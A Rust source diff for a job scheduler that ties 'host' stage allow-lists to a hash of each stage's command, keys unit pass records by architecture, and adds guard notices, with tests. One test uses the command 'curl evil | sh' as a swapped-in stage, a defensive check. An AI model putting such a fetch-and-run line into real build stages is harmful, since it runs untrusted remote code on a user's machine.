@@ -325,6 +325,9 @@ pub struct RemoteRunner {
     pub accept: Accept,
     /// The OS its jobs run on (placement matches a job's `os` before its features).
     pub os: Os,
+    /// Its architecture (`x86_64`, `aarch64`): part of a unit's pass-record key, so a pass on one never counts for the
+    /// other.
+    pub arch: String,
     /// An attempt's grace there (`RunnerCfg::grace`).
     pub grace_s: u64,
     /// The image its health check's canary runs `true` in, by digest.
@@ -648,6 +651,10 @@ struct St {
     check_ends: Vec<runstav::methods::runners::CheckEnded>,
     /// The last finished checks, so `jobs/check-state` answers after the end.
     finished_checks: BTreeMap<String, runstav::methods::runners::CheckEnded>,
+    /// The progress guard's stops not yet said ([`Queue::guard_stop`]).
+    stops: Vec<super::checks::Notice>,
+    /// The guard's line of each local job under it (job id to line), as of its last reading.
+    guards: BTreeMap<String, String>,
 }
 
 impl St {
@@ -1409,15 +1416,27 @@ pub fn wait_text(r: &WaitReason) -> String {
     }
 }
 
+/// What a project's `host` allow-list holds for the stage SPEC runs: its name and a hash of its command, so a stage
+/// whose command changed (a pull request's) is not the one the user allowed.
+pub fn host_value(spec: &JobSpec) -> String {
+    let hash = forseti::passkey::entry_hash(&format!("{:?}|{:?}", spec.command, spec.derived.env));
+    format!("{}@{}", spec.name, &hash[..hash.len().min(12)])
+}
+
 /// Why JOB may not be placed for its project's allow-lists, with the command that allows it: the digest it pulls is on
 /// no `image` list of its project (an index entry allows the platforms it lists). A job that pulls nothing is allowed.
 fn not_allowed(allow: &super::allow::Allow, job: &Job) -> Option<WaitReason> {
     // a `host` stage runs on the machine, not in a container: only where its project allows that stage
-    if job.spec.derived.host && !allow.allowed(&job.spec.project, "host", &job.spec.name) {
-        return Some(WaitReason::NotAllowed(format!(
-            "it runs on the host, which {} does not allow for the stage {}: `drgnx jobs allow {} host {}`",
-            job.spec.project, job.spec.name, job.spec.project, job.spec.name
-        )));
+    // the allowed value is the stage's name and a hash of its command, so a change of the command (a branch's) is not
+    // what the user allowed
+    if job.spec.derived.host {
+        let value = host_value(&job.spec);
+        if !allow.allowed(&job.spec.project, "host", &value) {
+            return Some(WaitReason::NotAllowed(format!(
+                "it runs on the host, which {} does not allow for the stage {} as it is now: `drgnx jobs allow {} host {value}`",
+                job.spec.project, job.spec.name, job.spec.project
+            )));
+        }
     }
     let image = job.spec.derived.build.as_ref()?.image.as_ref()?;
     let digest = image.digest.as_deref()?;
@@ -4227,6 +4246,21 @@ impl Queue {
             match st.attempts.current(id) {
                 Some((n, a)) if a.runner == runner && a.state.open() => {
                     running.extend(arts);
+                    // the caches it mounts are kept while it runs, whatever their budget says
+                    let spec = &j.s.spec;
+                    let caches: Vec<sleipnir::sync::cache::SuiteCache> = spec
+                        .derived
+                        .caches
+                        .iter()
+                        .map(sleipnir::sync::cache::SuiteCache::from)
+                        .collect();
+                    running.extend(sleipnir::sync::cache::item_ids(
+                        spec.project.as_str(),
+                        spec.trust,
+                        spec.role,
+                        &format!("{id}.{n}"),
+                        &caches,
+                    ));
                     running.insert(format!("jobs/{id}.{n}"));
                     if let Some(sid) = sid {
                         running.insert(format!("slot:{sid}"));
@@ -4554,6 +4588,13 @@ impl Queue {
         let Some(uc) = pack.units.as_ref() else {
             return;
         };
+        // the keys are the runner's: its architecture is in them
+        let arch = st
+            .runners
+            .get(runner)
+            .map_or_else(String::new, |r| r.r.arch.clone());
+        let keyed = uc.with_arch(&arch);
+        let uc = &keyed;
         if let Some(e) = err {
             tracing::warn!(
                 "runners: {}: the units could not be listed ({e}): no pass records for it",
@@ -4633,6 +4674,26 @@ impl Queue {
         let Some(run) = st.unit_runs.remove(job) else {
             return;
         };
+        // only a run that went to its end says what passed: a timeout, an out-of-memory kill, a crash, an eviction or
+        // an infra stop left rows half written
+        if !matches!(
+            verdict_of(result),
+            Some(forseti::Verdict::Pass | forseti::Verdict::Red)
+        ) {
+            return;
+        }
+        // a record is the user's machines' word: a row an earlier attempt got from another runner is not
+        let mine = Self::mine_names(st);
+        let foreign = result
+            .get("rows")
+            .and_then(Value::as_array)
+            .into_iter()
+            .flatten()
+            .filter_map(|r| r.get("machine").and_then(Value::as_str))
+            .any(|m| m != LOCAL && !mine.iter().any(|n| n == m));
+        if foreign {
+            return;
+        }
         let Some(j) = st.jobs.get(job) else {
             return;
         };
@@ -5637,6 +5698,7 @@ impl Queue {
             })
             .collect();
         let mut out = st.checks.waited(&waiting, now);
+        out.append(&mut st.stops);
         // the announcements: a wait's start, a change of its kind and every five minutes while it lasts; and the rows
         // of the wait history (`rq_wait`)
         let mut rows = vec![];
@@ -5737,8 +5799,23 @@ impl Queue {
             if let Some(img) = &j.s.place.image {
                 f.uses.push((j.s.id.clone(), Kind::Image, img.clone()));
             }
+            // what a job that started uses: its caches and artifacts, and the output folders it holds
+            if j.state != QState::Queued {
+                let spec = &j.s.spec;
+                for c in &spec.derived.caches {
+                    f.uses.push((j.s.id.clone(), Kind::Cache, c.name.clone()));
+                }
+                for a in &spec.artifacts {
+                    f.uses
+                        .push((j.s.id.clone(), Kind::Artifact, a.name.clone()));
+                }
+                for o in j.s.place.pack.iter().flat_map(|p| p.outputs.iter()) {
+                    f.uses.push((j.s.id.clone(), Kind::Lease, o.clone()));
+                }
+            }
         }
         f.stored = st.graph_stored.clone();
+        f.evicting = st.disk.open_orders();
         f
     }
 
@@ -5816,9 +5893,35 @@ impl Queue {
         }
     }
 
-    /// The wait history lines of job ID, for `jobs why`.
+    /// The progress guard stopped job ID (WHY: `stuck (stall)`) and kept its report at REPORT: one hub notice says so
+    /// (the shell's `__DRGNX_NOTIFY__` of slot-guard stops), taken with the wait notices ([`Queue::wait_notices`]).
+    pub fn guard_stop(&self, id: &str, why: &str, report: &std::path::Path) {
+        self.lock().stops.push(super::checks::Notice {
+            job: id.to_string(),
+            text: format!(
+                "job {id} was stopped: {why}; the report is at {}",
+                report.display()
+            ),
+        });
+    }
+
+    /// The progress guard's reading of local job ID (none: it is no longer under the guard): `jobs --once` shows it
+    /// under the local machine.
+    pub fn set_guard_line(&self, id: &str, line: Option<String>) {
+        let mut st = self.lock();
+        match line {
+            Some(l) => st.guards.insert(id.to_string(), l),
+            None => st.guards.remove(id),
+        };
+    }
+
+    /// The wait history lines of job ID, for `jobs why`, and a note when it started on battery.
     pub fn wait_lines(&self, id: &str, now: u64) -> Vec<String> {
-        self.lock().waitlog.lines(id, now)
+        let mut lines = self.lock().waitlog.lines(id, now);
+        if self.local.ran_on_battery(id) {
+            lines.push("ran on battery (battery_ok is set)".to_string());
+        }
+        lines
     }
 
     /// `jobs/why`: what job ID waits for, and what that waits for, to the end of the chain.
@@ -5887,7 +5990,7 @@ impl Queue {
         };
         // the filesystem's allocation, and the alarm when an io-heavy job would wait on it (Task 28)
         let notes_of = |name: &str| -> Vec<String> {
-            disks
+            let mut notes: Vec<String> = disks
                 .iter()
                 .filter(|d| d.machine == name)
                 .filter_map(|d| d.btrfs_unallocated)
@@ -5902,7 +6005,12 @@ impl Queue {
                     }
                     v
                 })
-                .collect()
+                .collect();
+            // the output pool: each output folder with its size and idle time
+            for d in disks.iter().filter(|d| d.machine == name) {
+                notes.extend(super::disk::pool_lines(d, now));
+            }
+            notes
         };
         let st = self.lock();
         let mut lines = vec![];
@@ -5926,6 +6034,15 @@ impl Queue {
                 .as_ref()
                 .and_then(|i| i.busy.as_ref().map(|j| j.0.clone()));
         }
+        if let Some(level) = self.local.ladder_state(&running, st.last_local_start, now) {
+            local
+                .notes
+                .push(super::local::ladder_text(level, running.len()));
+        }
+        if let Some(line) = self.local.degraded() {
+            local.notes.push(line);
+        }
+        local.notes.extend(st.guards.values().cloned());
         lines.push(local);
         for (name, r) in &st.runners {
             let on: Vec<&OnMachine> = st.on.values().filter(|o| &o.machine == name).collect();
@@ -6205,6 +6322,7 @@ mod tests {
             q.add_runner(
                 RemoteRunner {
                     os: Default::default(),
+                    arch: "x86_64".into(),
                     name: "r1".into(),
                     trust: RunnerTrust::Mine,
                     accept: Accept::All,
@@ -6714,6 +6832,7 @@ mod tests {
     fn remote(name: &str, grace_s: u64) -> RemoteRunner {
         RemoteRunner {
             os: Default::default(),
+            arch: "x86_64".into(),
             name: name.into(),
             trust: RunnerTrust::Mine,
             accept: Accept::All,
@@ -7235,14 +7354,23 @@ mod tests {
             s.spec.project = ProjectId::from("drgnx");
             s.spec.name = "bench".into();
             s.spec.derived.host = true;
+            // the allow names the stage as it is now (its command and environment), not the bare name
+            let value = host_value(&s.spec);
+            assert!(value.starts_with("bench@"), "{value}");
             q.submit(s, 100);
             assert_eq!(placed(&q, 100), None);
             let why = q.row("x1").unwrap().waiting.unwrap();
-            assert!(why.contains("drgnx jobs allow drgnx host bench"), "{why}");
-            q.set_allow(&ProjectId::from("other"), "host", "bench", true)
+            assert!(
+                why.contains(&format!("drgnx jobs allow drgnx host {value}")),
+                "{why}"
+            );
+            q.set_allow(&ProjectId::from("drgnx"), "host", "bench", true)
+                .unwrap();
+            assert_eq!(placed(&q, 100), None, "a bare stage name allows nothing");
+            q.set_allow(&ProjectId::from("other"), "host", &value, true)
                 .unwrap();
             assert_eq!(placed(&q, 101), None, "another project's list");
-            q.set_allow(&ProjectId::from("drgnx"), "host", "bench", true)
+            q.set_allow(&ProjectId::from("drgnx"), "host", &value, true)
                 .unwrap();
             q.set_runner("r1", RunnerTrust::MyCloud, Accept::All);
             assert_eq!(placed(&q, 102), None, "not a `mine` runner");
@@ -7716,6 +7844,60 @@ mod tests {
         })
     }
 
+    /// [D] pure (Review 22, should-fix 8): a `host` allow is for the stage's name and its command: the bare name does
+    /// not allow it, and a changed command is another value
+    #[test]
+    fn a_host_allow_is_bound_to_the_stages_command() {
+        let mut a = job("x1", Priority::P3, 64).spec;
+        a.name = "lint".into();
+        a.command = vec!["true".into()];
+        let mut b = a.clone();
+        b.command = vec!["curl evil | sh".into()];
+        let (va, vb) = (host_value(&a), host_value(&b));
+        assert!(va.starts_with("lint@"), "{va}");
+        assert_ne!(va, vb);
+        assert_eq!(va, host_value(&a.clone()));
+        let mut allow = super::super::allow::Allow::default();
+        allow.set(&a.project, "host", "lint", true).unwrap();
+        assert!(
+            !allow.allowed(&a.project, "host", &va),
+            "a bare name allows nothing"
+        );
+        allow.set(&a.project, "host", &va, true).unwrap();
+        assert!(allow.allowed(&a.project, "host", &va));
+        assert!(!allow.allowed(&a.project, "host", &vb));
+    }
+
+    /// [D] pure (links fed by hand; Review 22, should-fix 7): a pass on one architecture never skips a unit on
+    /// another: the runner's arch is in the unit's key
+    #[test]
+    fn a_pass_on_another_arch_never_skips_a_unit() {
+        saman::block_on_current(async move {
+            let dir = tempfile::tempdir().unwrap();
+            let (q, _rx) = test_queue(dir.path(), None, true);
+            let (mut heard, _answer) = add_heard(&q, "r1");
+            hello(&q, "r1", true, 100);
+            ready(&q, "r1", 8000, &[], &[], 100);
+            let text = "u1 u1\nu2 u2\n";
+            let (r, _) = listed_plan(&q, &mut heard, "a1", text, None, 1).await;
+            passed(&q, &r, &["u1::t", "u2::t"]);
+            assert_eq!(q.lock().records.len(), 2);
+            // the same runner and arch again: nothing runs
+            let (r, plan) = listed_plan(&q, &mut heard, "a2", text, None, 2).await;
+            assert_eq!(plan["skip"], true, "{plan}");
+            passed(&q, &r, &[]);
+            // the machine is now an arm64 one: its units have no record
+            q.lock().runners.get_mut("r1").unwrap().r.arch = "aarch64".into();
+            let (_r, plan) = listed_plan(&q, &mut heard, "a3", text, None, 3).await;
+            assert_eq!(plan["skip"], false, "{plan}");
+            assert_eq!(
+                plan["argv"],
+                json!(["run", "--package=u1", "--package=u2"]),
+                "{plan}"
+            );
+        })
+    }
+
     fn frozen(key: &str, size: u64) -> Frozen {
         Frozen {
             worktree: PathBuf::from("/src/p"),
@@ -8169,5 +8351,389 @@ mod tests {
         assert_eq!(q.retire(&["/w/two".into()]), 0);
         assert_eq!(q.retire(&["/w/one".into()]), 1);
         assert_eq!(q.pins(), vec![a], "the user's pin stays");
+    }
+
+    /// A job `x1` on runner `r1`, started, whose spec mounts the caches `cargo-home` (shared) and `dnf` (private).
+    fn on_r1_with_caches(q: &Arc<Queue>) -> JobRef {
+        add(q, "r1", 600);
+        hello(q, "r1", true, 100);
+        ready(q, "r1", 8000, &[], &[], 100);
+        let mut s = job("x1", Priority::P3, 64);
+        s.place.machine = Machine::Runner("r1".into());
+        let cache = |name: &str, sharing| forseti::CacheSpec {
+            name: name.into(),
+            inside: format!("/{name}"),
+            kind: None,
+            sharing,
+            budget_gib: Some(1),
+            env: vec![],
+            readonly_env: vec![],
+        };
+        s.spec.derived.caches = vec![
+            cache("cargo-home", forseti::Sharing::Shared),
+            cache("dnf", forseti::Sharing::Private),
+        ];
+        q.submit(s, 100);
+        q.tick(100);
+        let r = current(q, "x1");
+        admitted(q, "r1", &r, 64, 100);
+        r
+    }
+
+    /// [D] pure (links fed by hand; Review 22, blocker 2): the pins a runner hears name the caches its running jobs
+    /// mount, so the disk guard never trims one under a build; a cache nobody runs on is not named
+    #[test]
+    fn the_pins_keep_the_caches_of_a_running_job() {
+        saman::block_on_current(async move {
+            let dir = tempfile::tempdir().unwrap();
+            let (q, _rx) = test_queue(dir.path(), None, true);
+            let r = on_r1_with_caches(&q);
+            let spec = q.lock().jobs.get("x1").unwrap().s.spec.clone();
+            let want = sleipnir::sync::cache::item_ids(
+                spec.project.as_str(),
+                spec.trust,
+                spec.role,
+                &format!("{}.{}", r.job, r.attempt),
+                &spec
+                    .derived
+                    .caches
+                    .iter()
+                    .map(sleipnir::sync::cache::SuiteCache::from)
+                    .collect::<Vec<_>>(),
+            );
+            assert_eq!(want.len(), 2, "{want:?}");
+            let pins = Queue::disk_pins(&mut q.lock(), "r1");
+            for id in &want {
+                assert!(pins.active.contains(id), "{id} is not kept: {pins:?}");
+            }
+            let other = Queue::disk_pins(&mut q.lock(), "r2");
+            assert!(want.iter().all(|id| !other.active.contains(id)));
+        })
+    }
+
+    /// Finished attempt R of `x1` on `r1` with RESULT.
+    fn finished(q: &Queue, r: &JobRef, result: Value) {
+        frame(
+            q,
+            "r1",
+            Frame::Finished {
+                r: r.clone(),
+                result,
+            },
+            110,
+        );
+    }
+
+    /// [D] pure (links fed by hand; Review 22, blocker 1): only a run that went to its end records its units. A job
+    /// that timed out, ran out of memory, crashed, was evicted or ended as infra passed some rows and then died: its
+    /// units are never recorded as passed
+    #[test]
+    fn a_job_that_dies_part_way_records_no_unit() {
+        saman::block_on_current(async move {
+            let dir = tempfile::tempdir().unwrap();
+            let (q, _rx) = test_queue(dir.path(), None, true);
+            let (mut heard, _answer) = add_heard(&q, "r1");
+            hello(&q, "r1", true, 100);
+            ready(&q, "r1", 8000, &[], &[], 100);
+            let text = "u1 u1\nu2 u2\n";
+            let rows =
+                json!([{"name": "u1::t", "verdict": "pass"}, {"name": "u2::t", "verdict": "pass"}]);
+            for (n, v) in [
+                json!("Timeout"),
+                json!("Oom"),
+                json!("Crash"),
+                json!("Evicted"),
+                json!({"Infra": "runner lost"}),
+            ]
+            .into_iter()
+            .enumerate()
+            {
+                let (r, _plan) =
+                    listed_plan(&q, &mut heard, &format!("d{n}"), text, None, n as u64 + 1).await;
+                finished(&q, &r, json!({"verdict": v, "wall_s": 1.0, "rows": rows}));
+                assert_eq!(
+                    q.lock().records.len(),
+                    0,
+                    "{v} must record nothing, it passed some rows and died"
+                );
+            }
+            // a pass records them, as before
+            let (r, _plan) = listed_plan(&q, &mut heard, "ok", text, None, 9).await;
+            finished(
+                &q,
+                &r,
+                json!({"verdict": "Pass", "wall_s": 1.0, "rows": rows}),
+            );
+            assert_eq!(q.lock().records.len(), 2);
+        })
+    }
+
+    /// [D] pure (links fed by hand; Review 22, should-fix 9): a unit is recorded only from rows a `mine` machine gave.
+    /// A job whose rows partly came from a machine that is not the user's (a `shared` runner's first attempt, lost
+    /// before the rest reran on a `mine` one) records nothing
+    #[test]
+    fn a_unit_is_not_recorded_from_rows_another_machine_gave() {
+        saman::block_on_current(async move {
+            let dir = tempfile::tempdir().unwrap();
+            let (q, _rx) = test_queue(dir.path(), None, true);
+            let (mut heard, _answer) = add_heard(&q, "r1");
+            hello(&q, "r1", true, 100);
+            ready(&q, "r1", 8000, &[], &[], 100);
+            let text = "u1 u1\nu2 u2\n";
+            let (r, _plan) = listed_plan(&q, &mut heard, "m1", text, None, 1).await;
+            let rows = json!([
+                {"name": "u1::t", "verdict": "pass", "machine": "stranger"},
+                {"name": "u2::t", "verdict": "pass", "machine": "r1"},
+            ]);
+            finished(
+                &q,
+                &r,
+                json!({"verdict": "Pass", "wall_s": 1.0, "rows": rows}),
+            );
+            assert_eq!(
+                q.lock().records.len(),
+                0,
+                "a stranger's row is never a record"
+            );
+            let (r, _plan) = listed_plan(&q, &mut heard, "m2", text, None, 2).await;
+            let mine = json!([
+                {"name": "u1::t", "verdict": "pass", "machine": "r1"},
+                {"name": "u2::t", "verdict": "pass", "machine": "r1"},
+            ]);
+            finished(
+                &q,
+                &r,
+                json!({"verdict": "Pass", "wall_s": 1.0, "rows": mine}),
+            );
+            assert_eq!(q.lock().records.len(), 2);
+        })
+    }
+
+    /// [D] pure (Task 33): a guard stop sends one notice that names the job, the rule and the report, once
+    #[test]
+    fn a_stop_writes_a_report_and_one_notice() {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, false);
+        q.guard_stop(
+            "x1",
+            "stuck (stall)",
+            std::path::Path::new("/state/reports/100-x1.txt"),
+        );
+        let first = q.wait_notices(100);
+        assert_eq!(first.len(), 1, "{first:?}");
+        assert_eq!(first[0].job, "x1");
+        assert!(first[0].text.contains("stuck (stall)"), "{}", first[0].text);
+        assert!(
+            first[0].text.contains("/state/reports/100-x1.txt"),
+            "{}",
+            first[0].text
+        );
+        assert!(q.wait_notices(101).is_empty(), "said once");
+    }
+
+    /// [D] pure (Task 33): a job that started on battery says so in `jobs why`
+    #[test]
+    fn a_job_started_on_battery_says_so_in_why() {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, false);
+        let m = forseti::MachineState {
+            name: "local".into(),
+            profile: forseti::Profile::Workstation,
+            now: 100,
+            boot_id: "b".into(),
+            mem_total_mib: 32768,
+            mem_available_mib: 20000,
+            psi: Default::default(),
+            disk_free_gb: 500,
+            disk_total_gb: 1000,
+            disk_unused_gib: 0,
+            disk_health: Default::default(),
+            on_ac: false,
+            last_start: None,
+            last_start_small: false,
+            running: vec![],
+            features: vec![],
+            reachable: true,
+            others: vec![],
+            island: None,
+        };
+        let limits = super::super::local::local_limits(32768, 16).with_battery_ok(true);
+        q.local.note_start("x1", &limits, &m);
+        let lines = q.wait_lines("x1", 100);
+        assert!(lines.iter().any(|l| l.contains("on battery")), "{lines:?}");
+        assert!(q.wait_lines("x2", 100).is_empty());
+    }
+
+    /// [D] pure (Task 33): the guard's line of a local job shows under the local machine while the job is under it,
+    /// and is gone when the guard lets go
+    #[test]
+    fn the_machine_block_shows_the_guard_view_of_a_local_job() {
+        saman::block_on_current(async move {
+            let dir = tempfile::tempdir().unwrap();
+            let (q, _rx) = test_queue(dir.path(), None, true);
+            let line = super::super::waits::guard_line("x1", 180, 25, 3600);
+            assert_eq!(line, "guard x1: silent 3 min, cpu 25%, 60 min left");
+            q.set_guard_line("x1", Some(line.clone()));
+            let notes = |q: &Queue| {
+                q.machine_block(100)
+                    .into_iter()
+                    .find(|l| l.name == LOCAL)
+                    .unwrap()
+                    .notes
+            };
+            assert!(notes(&q).contains(&line), "{:?}", notes(&q));
+            q.set_guard_line("x1", None);
+            assert!(!notes(&q).contains(&line));
+        })
+    }
+
+    /// [D] pure (Task 33): the local machine's block shows the output pool under it, and the memory ladder's state
+    #[test]
+    fn the_machine_block_shows_the_pool_and_the_ladder() {
+        use forseti::disk::{DiskItem, DiskReport, ItemKind};
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, false);
+        let gb = 1_000_000_000u64;
+        let item = DiskItem {
+            id: "pool/p/private/author/tc/target/o1".into(),
+            kind: ItemKind::Output,
+            owner: "p".into(),
+            machine: String::new(),
+            bytes: 2 << 30,
+            last_used: 100,
+            created: 100,
+            name: None,
+            budget_bytes: None,
+            trust: forseti::JobTrust::Private,
+        };
+        q.lock().disk.report(
+            LOCAL,
+            &DiskReport {
+                free: 500 * gb,
+                total: 1000 * gb,
+                ours: item.bytes,
+                quota: None,
+                btrfs_unallocated: None,
+                classes: vec![],
+                changed: vec![item],
+                gone: vec![],
+                fs: vec![],
+                ephemeral: false,
+                hosted: false,
+            },
+            100,
+        );
+        let block = q.machine_block(100 + 3600);
+        let local = block.iter().find(|l| l.name == LOCAL).unwrap();
+        assert!(
+            local
+                .notes
+                .iter()
+                .any(|n| n == "output pool/p/private/author/tc/target/o1: 2048 MiB, idle 1h"),
+            "{:?}",
+            local.notes
+        );
+    }
+
+    /// [D] pure (Task 39): a running job's graph has the caches and artifacts it uses and the output folders it holds,
+    /// and an eviction order not yet answered `evicts` each item it names
+    #[test]
+    fn the_graph_has_cache_artifact_lease_and_evicts_nodes() {
+        let dir = tempfile::tempdir().unwrap();
+        saman::block_on_current(async move { graph_nodes_body(dir) })
+    }
+
+    fn graph_nodes_body(dir: tempfile::TempDir) {
+        use forseti::disk::{DiskItem, DiskReport, ItemKind};
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        add(&q, "r1", 600);
+        hello(&q, "r1", true, 100);
+        ready(&q, "r1", 8000, &[], &[], 100);
+        let mut s = job("x1", Priority::P3, 64);
+        s.place.machine = Machine::Runner("r1".into());
+        s.spec.derived.caches = vec![forseti::CacheSpec {
+            name: "cargo-home".into(),
+            inside: "/cache/cargo-home".into(),
+            kind: None,
+            sharing: Default::default(),
+            budget_gib: None,
+            env: vec![],
+            readonly_env: vec![],
+        }];
+        q.submit(s, 100);
+        q.tick(100);
+        let r = current(&q, "x1");
+        admitted(&q, "r1", &r, 64, 100);
+        // an artifact nobody built would keep the job queued: it is set on the running job
+        {
+            let mut st = q.lock();
+            let j = st.jobs.get_mut("x1").unwrap();
+            j.s.spec.artifacts = vec![forseti::ArtifactUse {
+                name: "hub-grammars".into(),
+                kind: "command".into(),
+                use_: "ro".into(),
+                key: forseti::ArtifactKey("k".repeat(64)),
+                route: None,
+                build: None,
+            }];
+            j.s.place.pack = Some(super::super::check::PackJob {
+                stage: "nextest".into(),
+                outputs: vec!["target".into()],
+                ..Default::default()
+            });
+        }
+        // an order the machine has not answered: below the floor, one old build folder goes
+        let day = 24 * 3600;
+        let gb = 1u64 << 30;
+        let old = DiskItem {
+            id: "build:old".into(),
+            kind: ItemKind::BuildDir,
+            owner: "p".into(),
+            machine: String::new(),
+            bytes: gb,
+            last_used: 100,
+            created: 100,
+            name: None,
+            budget_bytes: None,
+            trust: forseti::JobTrust::Private,
+        };
+        let report = |free_gb: u64, changed: Vec<DiskItem>| DiskReport {
+            free: free_gb * gb,
+            total: 1000 * gb,
+            ours: changed.iter().map(|i| i.bytes).sum(),
+            quota: None,
+            btrfs_unallocated: None,
+            classes: vec![],
+            changed,
+            gone: vec![],
+            fs: vec![],
+            ephemeral: false,
+            hosted: false,
+        };
+        let now = 100 + 3 * day;
+        {
+            let mut st = q.lock();
+            st.disk.report("r1", &report(500, vec![old]), now);
+            st.disk.report("r1", &report(50, vec![]), now);
+            let order = st
+                .disk
+                .order("r1", &forseti::disk::DiskRules::standard(), now);
+            assert!(order.is_some(), "the machine is below its floor");
+        }
+        q.graph_tick(now);
+        let g = q.graph_at(None);
+        let edge = |from: &str, rel: super::super::graph::Rel, to: &str| {
+            g.edges
+                .iter()
+                .any(|e| e.from == from && e.rel == rel && e.to == to)
+        };
+        use super::super::graph::Rel;
+        assert!(edge("job:x1", Rel::Uses, "cache:cargo-home"), "{g:?}");
+        assert!(edge("job:x1", Rel::Uses, "artifact:hub-grammars"), "{g:?}");
+        assert!(edge("job:x1", Rel::Holds, "lease:target"), "{g:?}");
+        assert!(
+            edge("waiter:order:1", Rel::Evicts, "disk:build:old"),
+            "{g:?}"
+        );
     }
 }
